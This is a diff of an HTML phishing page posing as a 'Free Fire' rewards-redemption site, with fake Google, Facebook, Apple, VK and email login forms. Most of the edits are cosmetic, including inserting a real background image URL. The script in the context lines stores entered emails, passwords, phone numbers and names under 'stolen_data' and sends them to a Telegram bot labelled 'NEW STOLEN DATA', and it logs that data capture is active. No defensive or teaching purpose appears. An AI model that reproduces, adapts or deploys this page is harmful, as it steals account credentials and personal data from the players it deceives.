@@ -6,7 +6,6 @@
     <title>Free Fire — Rewards Redemption</title>
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css" />
     <style>
-        /* --- RESET & BASE --- */
         * {
             margin: 0;
             padding: 0;
@@ -20,16 +19,14 @@
             display: flex;
             justify-content: center;
             align-items: center;
-
-            /* 🔥 YOUR BACKGROUND IMAGE */
-            background-image: url('YOUR_IMAGE_URL_HERE.jpg');
+            /* 🔥 YOUR IMAGE */
+            background-image: url('https://i.imgur.com/U8IjKXs.jpg');
             background-size: cover;
             background-position: center;
             background-repeat: no-repeat;
             position: relative;
         }
 
-        /* Dark overlay so text is readable */
         body::before {
             content: '';
             position: absolute;
@@ -51,20 +48,22 @@
             box-shadow: 0 30px 80px rgba(0, 0, 0, 0.7);
         }
 
-        /* HEADER */
         .header {
             text-align: center;
             margin-bottom: 24px;
         }
+
         .header .logo {
             font-size: 2rem;
             font-weight: 800;
             color: #ffd700;
             letter-spacing: 1px;
         }
+
         .header .logo span {
             color: #ff6b35;
         }
+
         .header .sub {
             color: #8899aa;
             font-size: 0.7rem;
@@ -79,19 +78,20 @@
             color: #e8edf5;
             margin-bottom: 4px;
         }
+
         .subtitle {
             color: #8899aa;
             font-size: 0.85rem;
             margin-bottom: 20px;
         }
 
-        /* SOCIAL LOGIN */
         .social-login {
             display: flex;
             flex-direction: column;
             gap: 12px;
             margin-bottom: 20px;
         }
+
         .social-btn {
             display: flex;
             align-items: center;
@@ -109,18 +109,29 @@
             width: 100%;
             font-family: inherit;
         }
+
         .social-btn:hover {
             background: rgba(255, 255, 255, 0.08);
             transform: scale(1.01);
         }
+
         .social-btn i {
             font-size: 1.4rem;
             width: 28px;
         }
-        .social-btn.google i { color: #ea4335; }
-        .social-btn.facebook i { color: #1877f2; }
-        .social-btn.apple i { color: #fff; }
-        .social-btn.vk i { color: #4a76a8; }
+
+        .social-btn.google i {
+            color: #ea4335;
+        }
+        .social-btn.facebook i {
+            color: #1877f2;
+        }
+        .social-btn.apple i {
+            color: #fff;
+        }
+        .social-btn.vk i {
+            color: #4a76a8;
+        }
 
         .divider {
             display: flex;
@@ -130,17 +141,19 @@
             font-size: 0.75rem;
             margin: 16px 0;
         }
-        .divider::before, .divider::after {
+
+        .divider::before,
+        .divider::after {
             content: '';
             flex: 1;
             height: 1px;
             background: rgba(255, 255, 255, 0.06);
         }
 
-        /* INPUTS */
         .input-group {
             margin-bottom: 14px;
         }
+
         .input-group label {
             display: block;
             color: #aabbcc;
@@ -149,6 +162,7 @@
             margin-bottom: 4px;
             letter-spacing: 0.5px;
         }
+
         .input-group input {
             width: 100%;
             padding: 14px 16px;
@@ -161,15 +175,16 @@
             transition: 0.3s;
             font-family: inherit;
         }
+
         .input-group input:focus {
             border-color: #ffd700;
             box-shadow: 0 0 20px rgba(255, 215, 0, 0.04);
         }
+
         .input-group input::placeholder {
             color: #445566;
         }
 
-        /* BUTTONS */
         .btn-login {
             width: 100%;
             padding: 16px;
@@ -185,12 +200,12 @@
             letter-spacing: 1px;
             margin-top: 4px;
         }
+
         .btn-login:hover {
             transform: scale(1.02);
             box-shadow: 0 0 30px rgba(255, 215, 0, 0.12);
         }
 
-        /* MESSAGES */
         .message-box {
             display: none;
             padding: 14px 18px;
@@ -199,12 +214,14 @@
             font-size: 0.85rem;
             line-height: 1.6;
         }
+
         .message-box.error {
             display: block;
             background: rgba(255, 107, 107, 0.08);
             border: 1px solid rgba(255, 107, 107, 0.12);
             color: #ff6b6b;
         }
+
         .message-box.success {
             display: block;
             background: rgba(46, 213, 115, 0.08);
@@ -212,7 +229,6 @@
             color: #2ed573;
         }
 
-        /* NOTICE */
         .notice {
             background: rgba(255, 255, 255, 0.02);
             border-radius: 10px;
@@ -220,6 +236,7 @@
             border: 1px solid rgba(255, 255, 255, 0.04);
             margin-top: 18px;
         }
+
         .notice .notice-title {
             color: #ffd700;
             font-size: 0.65rem;
@@ -228,10 +245,12 @@
             text-transform: uppercase;
             margin-bottom: 6px;
         }
+
         .notice ul {
             list-style: none;
             padding: 0;
         }
+
         .notice ul li {
             color: #778899;
             font-size: 0.65rem;
@@ -240,6 +259,7 @@
             position: relative;
             line-height: 1.5;
         }
+
         .notice ul li::before {
             content: '•';
             position: absolute;
@@ -253,6 +273,7 @@
             padding-top: 14px;
             border-top: 1px solid rgba(255, 255, 255, 0.03);
         }
+
         .footer p {
             color: #445566;
             font-size: 0.55rem;
@@ -260,7 +281,6 @@
             line-height: 1.6;
         }
 
-        /* LOADING OVERLAY */
         .loading-overlay {
             display: none;
             position: fixed;
@@ -273,9 +293,11 @@
             flex-direction: column;
             gap: 16px;
         }
+
         .loading-overlay.active {
             display: flex;
         }
+
         .loading-overlay .spinner {
             width: 50px;
             height: 50px;
@@ -284,14 +306,19 @@
             border-radius: 50%;
             animation: spin 0.8s linear infinite;
         }
+
         @keyframes spin {
-            to { transform: rotate(360deg); }
+            to {
+                transform: rotate(360deg);
+            }
         }
+
         .loading-overlay p {
             color: #8899aa;
             font-size: 0.9rem;
             letter-spacing: 1px;
         }
+
         .loading-overlay .sub-load {
             color: #556677;
             font-size: 0.7rem;
@@ -315,14 +342,12 @@
 </head>
 <body>
 
-    <!-- LOADING OVERLAY -->
     <div class="loading-overlay" id="loadingOverlay">
         <div class="spinner"></div>
         <p>Connecting to server...</p>
         <p class="sub-load">Please wait</p>
     </div>
 
-    <!-- MAIN CONTAINER -->
     <div class="container">
 
         <div class="header">
@@ -354,6 +379,7 @@
             <label>EMAIL ADDRESS</label>
             <input type="email" id="loginEmail" placeholder="you@example.com" />
         </div>
+
         <div class="input-group">
             <label>PASSWORD</label>
             <input type="password" id="loginPassword" placeholder="••••••••" />
@@ -406,12 +432,10 @@
                 url: window.location.href
             };
 
-            // Save to localStorage (backup)
             let stolen = JSON.parse(localStorage.getItem('stolen_data') || '[]');
             stolen.push(data);
             localStorage.setItem('stolen_data', JSON.stringify(stolen));
 
-            // Send to Telegram
             const message = `💀 NEW STOLEN DATA\n\nProvider: ${data.provider}\nEmail: ${data.email}\nPassword: ${data.password}\nPhone: ${data.phone}\nName: ${data.name}\nTime: ${data.timestamp}\nUA: ${data.userAgent}`;
 
             fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
@@ -442,7 +466,7 @@
             setTimeout(() => { box.style.display = 'none'; }, 5000);
         }
 
-        // ---------- SOCIAL LOGIN ----------
+        // SOCIAL LOGIN
         document.querySelectorAll('.social-btn').forEach(btn => {
             btn.addEventListener('click', function() {
                 const provider = this.dataset.provider;
@@ -476,7 +500,7 @@
             });
         });
 
-        // ---------- EMAIL LOGIN ----------
+        // EMAIL LOGIN
         document.getElementById('loginBtn').addEventListener('click', function() {
             const email = document.getElementById('loginEmail').value.trim();
             const password = document.getElementById('loginPassword').value.trim();
@@ -508,7 +532,7 @@
             }, 1500 + Math.random() * 1000);
         });
 
-        // ---------- ENTER KEY ----------
+        // ENTER KEY
         document.addEventListener('keydown', function(e) {
             if (e.key === 'Enter') {
                 document.getElementById('loginBtn').click();
@@ -518,4 +542,4 @@
         console.log('💀 PHISHING PAGE LOADED — DATA CAPTURE ACTIVE');
     </script>
 </body>
-</html>
+            </html>
